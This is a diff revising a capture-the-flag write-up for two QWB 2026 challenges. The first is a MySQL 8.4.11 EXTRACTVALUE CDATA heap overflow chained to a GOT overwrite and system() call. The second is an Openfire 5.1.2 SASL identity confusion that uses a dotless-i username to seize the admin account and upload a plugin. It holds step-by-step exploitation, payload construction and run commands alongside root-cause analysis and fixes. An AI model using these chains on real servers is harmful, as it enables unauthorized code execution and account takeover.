@@ -8,25 +8,26 @@ tags: ["QWB", "MySQL", "Openfire"]
 tocOpen: true
 ---
 
-This writeup covers two QWB 2026 challenges: a MySQL CDATA out-of-bounds write in mysql-shop and Openfire SASL identity confusion in happycms.
+Here are two challenges from QWB 2026. In mysql-shop, a low-privilege SQL query reaches an XML parsing bug and ultimately executes code. In happycms, Openfire applies two different username comparison rules, allowing a separate account to obtain an administrator identity.
 
 ## mysql-shop
 
 
-
 ### Approach
 
-Mallory has only the challenge-supplied `player` account with `SELECT` on `sample_store.*`. She passes unterminated CDATA to `EXTRACTVALUE`, causing an XML text node to carry an invalid enormous length. Subsequent node rendering overwrites an adjacent heap object. A long user-variable name containing NUL positions that object; the exploit leaks a libc pointer, overwrites writable `strlen@GOT`, and passes a shell command as a SELECT column name to `system`. On the authorized VM, the database container executed the command and the HTTP homepage became `pwned by Laboris`.
+The supplied `player` account can only `SELECT` from `sample_store.*`. Ordinary SQL file export is not available, but `EXTRACTVALUE` accepts XML we control. Following its CDATA parser reveals that an unterminated section produces an invalid length and eventually overwrites an adjacent heap object.
 
-This chain **requires an existing low-privilege `player` credential**. It does not demonstrate anonymous, account-free exploitation. It needs no database administrator privilege or victim interaction. The exploit uses MySQL over TCP/3306; HTTP/80 is used only to verify the outcome. The tested topology is a Debian 13.8 VM with MySQL 8.4.11 and Nginx containers sharing a site volume, where the database user can write `/srv/www/index.html`. This specific RCE chain also depends on the tested non-PIE binary, writable GOT, observed libc `strlen` IFUNC offset, SELECT metadata path, and SQL backslash escaping. Their prevalence in other installations is unknown.
+The plan is to shape the heap with a long user-variable name containing NUL, use the corrupted object to leak a libc pointer and overwrite `strlen@GOT`, then trigger `system` through SELECT column metadata. The exploit uses MySQL on port 3306; HTTP is only used to check whether the shared homepage changed.
 
-Available 8.4.0–8.4.11 release tags retain the invalid-length branch; inspected 8.4.13 and 8.4.13.1 source tags contain the fix. No public 8.4.12 tag was available to inspect, so it is not represented as an individually verified snapshot. The history shows that the [2006 Bug#18285 change](https://github.com/mysql/mysql-server/commit/9bf1fb4c198f6a80dbee8d0ff3e2f279a415ba89) introduced CDATA scanning and subtraction of the nine-byte opening and three-byte closing markers without rejecting a missing terminator; the [2026 Bug#39905057 change](https://github.com/mysql/mysql-server/commit/295b58e4d3be9cac3c9f8cf953255a7f89682e6e) added an unterminated-CDATA error path and is included in the 8.4.13 tag. 8.4.0 is the **earliest affected 8.4 release source inspected**, not a claim about the first affected MySQL release overall; intervening historical releases since 2006 were not individually inspected.
+This chain needs the challenge’s low-privilege credentials and depends on the target’s SQL escaping, writable GOT, libc offsets, and metadata path; it is not a generic exploit for every MySQL installation. In the tested setup, MySQL 8.4.11 and Nginx share a site volume that the database container can write.
+
+The available 8.4.0–8.4.11 tags retain the relevant branch, while the inspected 8.4.13 and 8.4.13.1 sources include a check; no public 8.4.12 tag was available to inspect. The [2006 change](https://github.com/mysql/mysql-server/commit/9bf1fb4c198f6a80dbee8d0ff3e2f279a415ba89) introduced the CDATA scanner, and the [2026 change](https://github.com/mysql/mysql-server/commit/295b58e4d3be9cac3c9f8cf953255a7f89682e6e) added an error for an unterminated section. Version 8.4.0 is only the earliest affected **8.4** tag inspected, not necessarily the first affected MySQL release.
 
 ### Root cause
 
 #### Entry point and invalid XML length
 
-We start with `SELECT EXTRACTVALUE(...)` sent by `player`. `Item_func_xml_extractvalue::val_str` obtains the XML argument, calls the parser, then renders the XPath node set. Its error path would turn a parse failure into SQL NULL, but this input does not take that path.
+Start at `SELECT EXTRACTVALUE(...)`. `Item_func_xml_extractvalue::val_str` parses the XML argument and renders the XPath node set. If the parser fails to report an error, rendering continues with the invalid node.
 
 **MySQL 8.4.11, `sql/item_xmlfunc.cc:2481-2497`**
 
@@ -93,7 +94,7 @@ static bool parse_xml(String *raw_xml, ParsedXML *parsed_xml_buf) {
 }
 ```
 
-The scanner initially sets both `a.beg` and `a.end` to the CDATA opener. The PoC suffix contains no `]]>`; the loop therefore never updates `a.end`, yet still labels the token `MY_XML_CDATA`.
+The first issue is the CDATA terminator. The scanner starts with `a.beg` and `a.end` at the same position. If it never finds `]]>`, `a.end` is not updated, but the token is still returned as `MY_XML_CDATA`.
 
 **MySQL 8.4.11, `strings/xml.cc:164-185`**
 
@@ -122,7 +123,7 @@ The scanner initially sets both `a.beg` and `a.end` to the CDATA opener. The PoC
     lex = MY_XML_CDATA;
 ```
 
-The parser unconditionally advances `a.beg` by nine and retreats `a.end` by three. Their actual difference is `-12`, which becomes `2^64 - 12` when converted to a 64-bit `size_t`. There is no unterminated-CDATA rejection before the callback.
+The parser then advances the beginning by nine bytes and moves the end back by three. The actual difference is `-12`, which becomes `2^64 - 12` when converted to a 64-bit `size_t`. The unterminated CDATA is not rejected before the callback.
 
 **MySQL 8.4.11, `strings/xml.cc:335-350`**
 
@@ -172,7 +173,7 @@ int xml_value(MY_XML_PARSER *st, const char *attr, size_t len) {
 }
 ```
 
-XPath rendering later passes that text-node length to `String::append`. The target character set takes the ASCII-compatible branch: `m_length + arg_length` wraps while `memcpy` still receives the enormous length. A local debugger recorded `18446744073709551604` at this call and showed corruption of the adjacent heap object.
+The overwrite happens during XPath rendering. The node length reaches `String::append`; on the target’s ASCII-compatible character-set path, `m_length + arg_length` wraps while `memcpy` still receives the huge length. In local debugging, the argument was `18446744073709551604`, and the adjacent heap object was overwritten.
 
 **MySQL 8.4.11, `sql/item_xmlfunc.cc:162-184`**
 
@@ -232,7 +233,7 @@ bool String::append(const char *s, size_t arg_length) {
 
 #### Controlled object, leak, and write
 
-The PoC positions a persistent object with a quoted user-variable name containing `\0`. The grammar accepts a text token after `@`; the lexer decodes `\0` to NUL under the target SQL mode. The target's queried `@@sql_mode` does not contain `NO_BACKSLASH_ESCAPES`.
+The overwrite needs a useful adjacent object. The PoC uses a quoted user-variable name containing `\0`: the grammar accepts a text token after `@`, and the target’s `@@sql_mode` does not include `NO_BACKSLASH_ESCAPES`, so the lexer decodes `\0` as NUL.
 
 **MySQL 8.4.11, `sql/sql_yacc.yy:11456-11470`**
 
@@ -277,7 +278,7 @@ rvalue_system_or_user_variable:
                 break;
 ```
 
-The name check stops at NUL, whereas allocation uses `name.length()`. The prefix passes the length check while the suffix still controls the `user_var_entry` allocation size. This is a layout aid, not the out-of-bounds write itself.
+The name check stops at NUL, but allocation still uses the full `name.length()`. The prefix therefore passes the check while the suffix controls the size of the `user_var_entry` allocation. This helps arrange the heap; it is not the cause of the out-of-bounds write.
 
 **MySQL 8.4.11, `sql/table.cc:3783-3812`**
 
@@ -335,7 +336,7 @@ user_var_entry *user_var_entry::create(THD *thd, const Name_string &name,
 }
 ```
 
-The object contains `m_ptr`, `m_length`, `m_type`, and `m_owner` in order. The PoC points `m_ptr` at writable `strlen@GOT`, sets the length to 16, and points `m_owner` at usable zero-initialized lock storage in the target image. `SELECT HEX(@victim)` then reads the libc pointer from the GOT; this leak was observed on the VM.
+The PoC changes the `user_var_entry` fields: `m_ptr` points to writable `strlen@GOT`, the length is set to 16, and `m_owner` points to usable zero-initialized lock storage in the target image. `SELECT HEX(@victim)` then reads a libc pointer from the GOT. This leak was observed in the VM.
 
 **MySQL 8.4.11, `sql/item_func.h:3110-3136`**
 
@@ -369,7 +370,7 @@ The object contains `m_ptr`, `m_length`, `m_type`, and `m_owner` in order. The P
   DTCollation collation;      // Collation with attributes
 ```
 
-The write assigns a 15-byte string. `store` calls `mem_realloc` with length 16, matching the forged `m_length`, so it skips `my_realloc` and writes directly to `m_ptr`. The first eight bytes are the calculated `system` address; the next seven preserve the adjacent GOT pointer, and the terminating NUL replaces its already-zero high byte.
+For the write, the PoC assigns a 15-byte string. `store` passes a length of 16 to `mem_realloc`, matching the forged `m_length`, so reallocation is skipped and the bytes go directly to `m_ptr`. The first eight bytes contain the calculated `system` address; the next seven preserve the adjacent GOT pointer, and the final NUL replaces its already-zero high byte.
 
 **MySQL 8.4.11, `sql/item_func.cc:6096-6112`**
 
@@ -424,7 +425,7 @@ bool user_var_entry::store(const void *from, size_t length, Item_result type) {
 
 #### Command trigger and fix
 
-The protocol calls `strlen` on a SELECT column name while sending metadata. The PoC uses a shell command as a SELECT literal, which this build exposes as `field->col_name`; local GDB tracing confirmed that argument. Once the GOT slot points to `system`, the call executes `printf 'pwned by Laboris' > /srv/www/index.html`. The target's HTTP response confirms that the file contents changed.
+One call remains. When sending SELECT metadata, MySQL calls `strlen` on the column name. This build uses the SELECT literal as `field->col_name`, which local GDB tracing confirmed. After the GOT overwrite, the column name `printf 'pwned by Laboris' > /srv/www/index.html` becomes the argument to `system`.
 
 **MySQL 8.4.11, `sql/protocol_classic.cc:3179-3189`**
 
@@ -481,21 +482,21 @@ The MySQL 8.4.13 source adds a separate unterminated-CDATA token and returns an 
         continue;
 ```
 
-A fix should require a real closing delimiter, ensure `end >= beg`, and return an error before converting any pointer difference to an unsigned length. Regression coverage should include missing and present terminators, long prefixes, and the low-privilege SELECT path.
+The fix needs to verify the closing delimiter and ensure `end >= beg` before calculating the length. I inspected the fixed source, but did not run the same PoC against 8.4.13.
 
 ### Exploitation and verification
 
 The test environment was the official MySQL 8.4.11 container with Oracle Linux 9 userland inside an x86-64 Debian 13.8 VM; the attacker client used Python 3.14.6 and PyMySQL 1.4.6. Actual `SHOW GRANTS` output gave `USAGE ON *.*` and `SELECT ON sample_store.*`; `@@secure_file_priv` was `NULL`, and `@@sql_mode` did not contain `NO_BACKSLASH_ESCAPES`. Ordinary SQL file export was therefore not the homepage-write route.
 
-The PoC file is `poc/exploit_mysql_shop.py`, SHA-256 `d8edd4e9e95650753d316032d0f96afb0db691e46f95bf299215b59f7cf2ac0f`. Save the code below as `poc/exploit_mysql_shop.py`, install PyMySQL, and provide the supplied `player` password using `--password` or `MYSQL_SHOP_PASSWORD`:
+Save the script below as `poc/exploit_mysql_shop.py`, install PyMySQL, and provide the supplied `player` password with `--password` or `MYSQL_SHOP_PASSWORD`:
 
 ```bash
 python3 poc/exploit_mysql_shop.py --password "$MYSQL_SHOP_PASSWORD"
 ```
 
-This is a **MySQL-protocol** finding; no HTTP request triggers the flaw. The raw MySQL wire packets were not preserved. Through PyMySQL `cursor.execute`, the executed script sent COM\_QUERY statements including `SELECT EXTRACTVALUE(%s, '/')`, `SELECT HEX(@victim)`, `SELECT HEX(@victim:=%s)`, and `SELECT %s`. This describes the actual PoC source input; it is **not presented as a captured wire transcript**. The complete source below determines every variable-name, XML-suffix, and assignment byte. The XML parameter is `b"P" * 352 + b"<![CDATA[" + forged_suffix()` with no CDATA terminator; the final SELECT parameter is the shell command that writes the shared homepage.
+The trigger uses the **MySQL protocol**, not HTTP. The script executes `EXTRACTVALUE`, reads and assigns the user variable, and sends the final SELECT. Its XML argument is `b"P" * 352 + b"<![CDATA[" + forged_suffix()`, deliberately without a CDATA terminator. The source and run output were preserved; the raw MySQL packets were not.
 
-Local control: eight grooming sessions using closed CDATA and a long comment completed normally; the malformed exploit query on the identical local image leaked libc, a GDB hardware watchpoint recorded the GOT write, and the command-created marker file existed in that isolated container. The first target attempt without grooming missed the heap layout. The eight valid grooming sessions then preceded a successful target chain. Before exploitation the homepage included `<h1>Sample store</h1>`; after the first success an independent `curl` returned `pwned by Laboris`. The standalone delivered program was run again against the target and produced:
+In a local control, eight grooming queries with closed CDATA completed normally. The malformed query then leaked libc in the matching local image, and a GDB hardware watchpoint recorded the GOT write. The first target attempt without grooming missed the heap layout; after eight grooming queries, the chain succeeded. The original homepage contained `<h1>Sample store</h1>`; an independent `curl` returned `pwned by Laboris` after exploitation:
 
 ```txt
 attempt 1: heap grooming
@@ -503,7 +504,7 @@ libc=0x7fc03f45b000 system=0x7fc03f4aa520
 verified http://192.168.100.123/: pwned by Laboris
 ```
 
-`python3 -m py_compile` passed. This is actual target output, not a prediction. No 8.4.13 runtime test was performed. The PoC changes the homepage and a missed layout can restart `mysqld`; the challenge snapshot is the appropriate reset mechanism. The successful homepage was left intact as requested.
+The script changes the shared homepage, and a missed heap layout can restart `mysqld`. This output is from the target environment; 8.4.13 was only checked at the source level.
 
 Complete Python PoC:
 
@@ -694,24 +695,23 @@ if __name__ == "__main__":
 ## happycms
 
 
-
 ### Approach
 
-Mallory starts without an account or credentials. She registers `admın` (the middle character is U+0131, dotless i) through XMPP in-band registration, authenticates with her chosen password as the SASL PLAIN authentication identity (`authcid`), and requests `admin` as the authorization identity (`authzid`). The default case insensitive policy uses Java `equalsIgnoreCase` and treats these distinct stored usernames as the same identity. The server binds `admin@192.168.247.128/laboris`. Mallory then changes the real administrator password through that XMPP session, logs into the HTTP admin console, and uploads a Java plugin. In the lab, the plugin rewrote the public homepage; an independent unauthenticated GET returned `Hacked by Laboris`. The crossed boundary is between `authcid` and `authzid`. The exploit did not steal a session, break TLS, use a pre-existing account, or use SSH.
+Start with Openfire’s XMPP registration and SASL authentication. Register `admın`, where `ı` is U+0131, the dotless i. The account store treats it as distinct from `admin`, but the default authorization policy compares them with Java’s `equalsIgnoreCase` and considers them equal.
 
-The authorized target was an Ubuntu 24.04.3 x86\_64 lab VM at `192.168.247.128`, with XMPP on 5222 and the HTTP console on 9090. The chain needs in-band registration, password changes, `xmpp.auth.ignorecase`, and plugin upload enabled, plus an existing `admin` user. The 5.1.2 JAR defaults support these settings; the end-to-end VM run confirms the effective lab path. Deployment prevalence is unknown. One complete successful run is preserved; it does not establish a general success rate.
+Authenticate as `admın` using the password chosen at registration while requesting authorization as `admin`. Once the session is bound, change the real administrator password over XMPP, log in to the management console, and upload a plugin. In the test, the plugin rewrote the public homepage, and an unauthenticated request returned `Hacked by Laboris`.
 
-I checked the JARs extracted read-only from the VM disk, JADX 1.5.6 reconstructions, the PoC, and the preserved run record. The original raw HTTP plugin upload POST was not retained; the verification below notes this evidence gap.
+The chain requires in-band registration, password changes, the default case-insensitive authorization policy, and plugin upload to be enabled, as well as an existing `admin` account. The test used Openfire 5.1.2, XMPP on port 5222, and the management console on port 9090. One complete successful run was retained; other deployments may not meet these conditions.
 
 ### Root cause
 
-**Expected boundary.** Because the account store distinguishes the usernames, the password for `admın` should authenticate only `admın`, not authorize `admin`. The assessed Openfire 5.1.2 main JAR is `../../extracted/openfire/lib/xmppserver-5.1.2.jar`, SHA-256 `7242ef85fc86f3bb762c63a5ee4a428634fbe81b47bfda3220891f8354c47e2e`. Its dependency `../../extracted/openfire/lib/libidn-1.35.jar` has SHA-256 `9090d92c93fc270c592680090473aae73e59131db2b6291f62025fc2c158d32d`. The following Java excerpts are JADX 1.5.6 reconstructions of these exact JARs. Their line numbers are generated decompiler locations, not original source locations. The packaged `web.xml` and delivered plugin source are labeled separately. Bytecode checks also confirmed that `DefaultAuthorizationPolicy` invokes `String.equalsIgnoreCase`, `UserManager` invokes `Stringprep.nodeprep`, and `IQRegisterHandler` uses the shown defaults and calls `User.setPassword`.
+The Java excerpts below were reconstructed with JADX 1.5.6 from the Openfire 5.1.2 and libidn 1.35 JARs on the VM. Line numbers refer to the decompiler output, not original source. Bytecode checks also confirmed the key calls. Start with registration: how can `admın` remain a separate user and later be treated as `admin`?
 
 #### Anonymous registration of a distinct account
 
 The registration handler defaults in-band registration and password changes to true unless overridden. A writable user provider is another prerequisite in this lab.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 93–96 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX reconstruction, 93–96):**
 
 ```java
         JiveGlobals.migrateProperty("register.inband");
@@ -722,7 +722,7 @@ The registration handler defaults in-band registration and password changes to t
 
 The XMPP `jabber:iq:register` `set` IQ reaches this handler. A missing session is rejected, but an unauthenticated connected session can still enter the `set` branch. These two excerpts are from one large function; its `get` query branch between them is omitted.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 100–111 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX reconstruction, 100–111):**
 
 ```java
     public IQ handleIQ(IQ packet) throws PacketException, UnauthorizedException {
@@ -739,7 +739,7 @@ The XMPP `jabber:iq:register` `set` IQ reaches this handler. A missing session i
         }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/handler/IQRegisterHandler.java`, generated lines 149–298 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/handler/IQRegisterHandler.java` (JADX reconstruction, 149–298):**
 
 ```java
         } else if (IQ.Type.set.equals(packet.getType())) {
@@ -894,11 +894,11 @@ The XMPP `jabber:iq:register` `set` IQ reaches this handler. A missing session i
         return null;
 ```
 
-The first request supplies `<username>admın</username>` and a random password chosen by Mallory. `session.isAuthenticated()` is false, `registrationEnabled` is true, and the password is nonempty, so `createUser(username, password, name, email)` runs and a success IQ is sent. The second request supplies `<username>admin</username>` and a new password from the bound session. Now `session.isAuthenticated()` is true, `onlyPassword` is true, `canChangePassword` is true, and `getUser(session.getUsername())` resolves the real `admin`. `user2.getUsername().equalsIgnoreCase(username)` is true, so `user2.setPassword(password)` executes without requiring the old administrator password. Disabling password changes would take the earlier forbidden branch.
+The first request registers `admın` on an unauthenticated but connected session, using a password we choose. With in-band registration enabled, the handler calls `createUser` and returns success. After the later step binds an `admin` session, a password-only request reaches `user2.setPassword(password)` without the old administrator password. Password changes must also be enabled.
 
 `createUser` runs the final account key through libidn `nodeprep` before passing it to the provider.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/user/UserManager.java`, generated lines 102–128 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/user/UserManager.java` (JADX reconstruction, 102–128):**
 
 ```java
     public User createUser(String username, String password, String name, String email) throws UserAlreadyExistsException {
@@ -930,7 +930,7 @@ The first request supplies `<username>admın</username>` and a random password c
     }
 ```
 
-**`../../extracted/openfire/lib/libidn-1.35.jar` → `gnu/inet/encoding/Stringprep.java`, generated lines 53–85 (JADX 1.5.6, bounded exact excerpt).**
+**`gnu/inet/encoding/Stringprep.java` (JADX reconstruction, 53–85):**
 
 ```java
     public static String nodeprep(String str) throws StringprepException, NullPointerException {
@@ -974,7 +974,7 @@ An independent Java check with this libidn 1.35 JAR found `nodeprep("admın") ==
 
 The script sends a Base64 encoding of UTF-8 `admin\0admın\0<registration password>` as its PLAIN payload. The first field is requested `authzid`; the second is password-checked `authcid`. The following function passes them separately to the password and authorization callbacks.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/sasl/SaslServerPlainImpl.java`, generated lines 36–83 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/sasl/SaslServerPlainImpl.java` (JADX reconstruction, 36–83):**
 
 ```java
     public byte[] evaluateResponse(byte[] response) throws SaslException {
@@ -1027,7 +1027,7 @@ The script sends a Base64 encoding of UTF-8 `admin\0admın\0<registration passwo
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/net/XMPPCallbackHandler.java`, generated lines 25–77 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/net/XMPPCallbackHandler.java` (JADX reconstruction, 25–77):**
 
 ```java
     public void handle(Callback[] callbacks) throws UnsupportedCallbackException, IOException {
@@ -1085,9 +1085,9 @@ The script sends a Base64 encoding of UTF-8 `admin\0admın\0<registration passwo
     }
 ```
 
-`VerifyPasswordCallback` calls `AuthFactory.authenticate` with `name=admın` and Mallory’s chosen password; successful verification does not check the admin password. `AuthorizeCallback` keeps distinct `authcid=admın` and `authzid=admin`. They fail the exact equality mapping branch, then call `AuthorizationManager.authorize(admin, admın)`. On success the callback’s authorized ID is `admin`, and PLAIN succeeds.
+`VerifyPasswordCallback` calls `AuthFactory.authenticate` with `admın` and the registration password; it never checks the administrator’s password. The authorization callback then keeps `authcid=admın` and `authzid=admin` separate and calls `AuthorizationManager.authorize(admin, admın)`. If authorization succeeds, the resulting identity is `admin`.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/auth/DefaultAuthorizationPolicy.java`, generated lines 13–79 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/auth/DefaultAuthorizationPolicy.java` (JADX reconstruction, 13–79):**
 
 ```java
     public static final SystemProperty<Boolean> IGNORE_CASE = SystemProperty.Builder.ofType(Boolean.class).setKey("xmpp.auth.ignorecase").setDefaultValue(true).setDynamic(true).build();
@@ -1159,7 +1159,7 @@ The script sends a Base64 encoding of UTF-8 `admin\0admın\0<registration passwo
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/auth/AuthorizationManager.java`, generated lines 76–100 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/auth/AuthorizationManager.java` (JADX reconstruction, 76–100):**
 
 ```java
     public static boolean authorize(String authzid, String authcid) {
@@ -1193,7 +1193,7 @@ With default `IGNORE_CASE=true` and no realms, `authzUser.equals(authcUser)` is 
 
 The session code below shows how the auth token establishes the JID and why later `getUsername()` returns its node. The recorded bind result `admin@192.168.247.128/laboris` independently confirms the effect in the VM.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/session/LocalClientSession.java`, generated lines 342–367 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/session/LocalClientSession.java` (JADX reconstruction, 342–367):**
 
 ```java
     public String getUsername() throws UserNotFoundException {
@@ -1228,7 +1228,7 @@ The session code below shows how the auth token establishes the JID and why late
 
 The packaged `web.xml` applies the `AuthCheck` filter to `*.jsp`.
 
-**`../../extracted/openfire/plugins/admin/webapp/WEB-INF/web.xml`, lines 68–71 (packaged original text).**
+**`openfire/plugins/admin/webapp/WEB-INF/web.xml` (packaged file, 68–71):**
 
 ```xml
     <filter-mapping>
@@ -1237,7 +1237,7 @@ The packaged `web.xml` applies the `AuthCheck` filter to `*.jsp`.
     </filter-mapping>
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/AuthCheckFilter.java`, generated lines 142–177 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/AuthCheckFilter.java` (JADX reconstruction, 142–177):**
 
 ```java
     public void doFilter(ServletRequest req, ServletResponse res, FilterChain chain) throws ServletException, IOException {
@@ -1278,9 +1278,9 @@ The packaged `web.xml` applies the `AuthCheck` filter to `*.jsp`.
     }
 ```
 
-An unauthenticated request for `/plugin-admin.jsp` is therefore redirected by the filter; the independent raw request below confirms the 302 response. After the real `admin` password has changed, the script submits `username=admin`, the new password, and matching CSRF cookie and field to the HTTP login. The generated JSP checks admin status, calls `AuthFactory.authenticate`, and puts the token in the session. This is a bounded continuous excerpt from the generated JSP; its HTML template and other authentication modes are outside the excerpt.
+An unauthenticated request to `/plugin-admin.jsp` is redirected; the retained request below returned 302. After changing the administrator password, the script logs in using the new password and matching CSRF cookie and field. The login code checks admin status, calls `AuthFactory.authenticate`, and stores the token in the session. The excerpt shows the relevant continuous section.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/admin/login_jsp.java`, generated lines 220–266 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/admin/login_jsp.java` (JADX reconstruction, 220–266):**
 
 ```java
                 String username = ParamUtils.getParameter(request, "username");
@@ -1334,7 +1334,7 @@ An unauthenticated request for `/plugin-admin.jsp` is therefore redirected by th
 
 The upload servlet is mapped to `/plugin-admin.jsp`, with upload enabled by default.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/servlet/PluginServlet.java`, generated lines 27–33 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/servlet/PluginServlet.java` (JADX reconstruction, 27–33):**
 
 ```java
 @WebServlet({"/plugin-admin.jsp"})
@@ -1346,7 +1346,7 @@ public class PluginServlet extends HttpServlet {
     public static final SystemProperty<List<String>> EXPECTED_CONTENTTYPE = SystemProperty.Builder.ofType(List.class).setKey("plugins.upload.content-type-check.expected-value").setDefaultValue(List.of("application/x-java-archive", "application/java-archive")).setDynamic(true).buildList(String.class);
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/admin/servlet/PluginServlet.java`, generated lines 57–142 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/admin/servlet/PluginServlet.java` (JADX reconstruction, 57–142):**
 
 ```java
     protected void doPost(HttpServletRequest request, HttpServletResponse response) throws ServletException, IOException {
@@ -1439,7 +1439,7 @@ public class PluginServlet extends HttpServlet {
 
 The script supplies `uploadplugin`, a `csrf` field matching the cookie, and a plugin JAR in `uploadfile`. The filter first requires the admin session. In the servlet, the CSRF check passes and `uploadEnabled && uploadPlugin` is true; it reads the upload and calls `installPlugin`. The script treats `uploadsuccess=true` in the final URL as POST acceptance. Neither the original POST bytes nor its original redirect response was preserved.
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/container/PluginManager.java`, generated lines 127–191 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/container/PluginManager.java` (JADX reconstruction, 127–191):**
 
 ```java
     public boolean installPlugin(InputStream in, String pluginFilename) {
@@ -1509,7 +1509,7 @@ The script supplies `uploadplugin`, a `csrf` field matching the cookie, and a pl
     }
 ```
 
-**`../../extracted/openfire/lib/xmppserver-5.1.2.jar` → `org/jivesoftware/openfire/container/PluginManager.java`, generated lines 363–399 (JADX 1.5.6, bounded exact excerpt).**
+**`org/jivesoftware/openfire/container/PluginManager.java` (JADX reconstruction, 363–399):**
 
 ```java
             Document pluginXML = SAXReaderUtil.readDocument(pluginConfig.toFile());
@@ -1551,7 +1551,7 @@ The script supplies `uploadplugin`, a `csrf` field matching the cookie, and a pl
                 Thread.currentThread().setContextClassLoader(oldLoader);
 ```
 
-`installPlugin` checks the JAR magic bytes and `plugin.xml`, writes to the plugins directory, and triggers the monitor. The loader excerpt reads the class from `plugin.xml`, instantiates the Java plugin, and invokes `initializePlugin`. That excerpt is bounded within a larger `loadPlugin` method: earlier version/dependency checks and later initialization handling are omitted; the observed plugin effect shows those guards were passed in the lab. The delivered plugin source is:
+`installPlugin` checks the JAR and `plugin.xml`, writes the plugin to disk, and triggers loading. The loader reads the class from `plugin.xml`, creates the plugin, and calls `initializePlugin`. The larger method’s version and dependency checks are omitted here; the observed plugin effect shows that they passed in this test. The plugin code follows:
 
 **`poc/LaborisPlugin.java`, lines 1–29 (delivered payload source).**
 
@@ -1589,13 +1589,13 @@ public final class LaborisPlugin implements Plugin {
 
 Its `initializePlugin` writes the shown HTML to the admin webapp’s public homepage. An independent unauthenticated GET returned the same body, showing that plugin code ran and affected the public page in this lab. This does not establish root privileges for the Openfire process.
 
-**Version scope and proposed fix.** Official upstream source history informs releases only; it does not replace the assessed JAR above. Commit `be0eb669f87392affb67adddabd1571351e3ae40` dated 2022-05-18 changed the authorization comparison from lowercasing both names to `equalsIgnoreCase` during a system property refactor. Directly inspected v4.7.5 retains the older comparison; v4.8.0beta is the first tag containing the commit; inspected v4.8.0, v4.9.2, v5.0.0, and v5.1.2 contain the newer comparison. This establishes identity-policy behavior only. The complete exploit ran only on 5.1.2; intermediate patch releases and branch tips were not individually tested. No fixed release was verified, and upstream `main` still had this check when fetched.
+**Version history.** Commit `be0eb669f87392affb67adddabd1571351e3ae40` on 2022-05-18 changed the comparison from lowercasing both names to `equalsIgnoreCase`. The inspected v4.7.5 uses the older comparison; v4.8.0beta is the earliest tag containing the commit, and the inspected v4.8.0, v4.9.2, v5.0.0, and v5.1.2 use the newer comparison. The complete chain was only tested on 5.1.2, so this does not establish exploitability on every other release. No fixed version was confirmed; upstream `main` still had the check when fetched.
 
-The default authorization policy should permit `authcid` to claim `authzid` only when both resolve to the same account under the **same canonicalization rule used by account storage**. Different accounts should require an explicit authorized proxy policy. Unicode case folding alone must not establish account identity. A regression test should register `admın` through the real XMPP path, confirm it remains a distinct account from `admin`, then assert that its password cannot authorize `admin` or change the admin password. Also test ordinary same-account login, valid configured proxy authorization, and denial when registration or password changes are disabled. This is a proposed fix, not a verified shipped patch.
+A fix would compare identities using the **same canonicalization rules as account storage**. The default policy should allow the request only when both resolve to the same account; distinct accounts need an explicit proxy authorization policy. Unicode case folding alone is not enough to establish account identity. This is a proposed fix, not a verified patch.
 
 ### Exploitation and verification
 
-**Environment and prerequisites.** Authorized Ubuntu 24.04.3 x86\_64 lab VM, Openfire 5.1.2, ports 5222/9090, existing `admin` account, and effective in-band registration, password changes, default case insensitive authorization, and plugin upload. The Java libidn dependency is 1.35. The script uses STARTTLS but disables client certificate verification for the lab; exploitation does not rely on breaking TLS. Run from a fresh snapshot or a state in which `admın` has not been registered. The script changes the admin password, installs a plugin, and overwrites the homepage, so run it only in a restorable authorized lab and restore the snapshot afterward if needed.
+**Environment and prerequisites.** Authorized Ubuntu 24.04.3 x86\_64 lab VM, Openfire 5.1.2, ports 5222/9090, existing `admin` account, and effective in-band registration, password changes, default case-insensitive authorization, and plugin upload. The Java libidn dependency is 1.35. The script uses STARTTLS but disables client certificate verification for the lab; exploitation does not rely on breaking TLS. Run from a fresh snapshot or a state in which `admın` has not been registered. The script changes the admin password, installs a plugin, and overwrites the homepage, so run it only in a restorable authorized lab and restore the snapshot afterward if needed.
 
 Save the complete script below as `poc/happycms_exploit.py` and run:
 
